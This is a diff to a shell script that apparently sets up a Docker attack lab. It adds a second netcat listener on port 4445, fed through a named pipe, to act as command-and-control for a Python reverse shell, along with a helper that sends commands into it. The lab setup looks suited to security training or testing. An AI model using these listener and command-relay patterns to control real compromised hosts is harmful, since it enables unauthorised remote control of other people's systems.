@@ -45,6 +45,8 @@ lab_up() {
       apt-get install -y -qq nmap netcat-openbsd sshpass curl python3 iproute2 >/dev/null 2>&1
       mkfifo /tmp/c2in
       (tail -f /tmp/c2in | nc -lk 4444 >/tmp/c2out 2>&1) &
+      mkfifo /tmp/c2in2
+      (tail -f /tmp/c2in2 | nc -lk 4445 >/tmp/c2out2 2>&1) &   # W3: C2 de la reverse shell en Python
       touch /ready
       sleep infinity' >/dev/null
 
@@ -58,3 +60,4 @@ lab_up() {
 
 # Envía una orden al reverse shell a través del C2 del atacante.
 c2_send() { docker exec "$ATT" bash -c "echo '$1' > /tmp/c2in"; }
+c2_send2() { docker exec "$ATT" bash -c "echo '$1' > /tmp/c2in2"; }
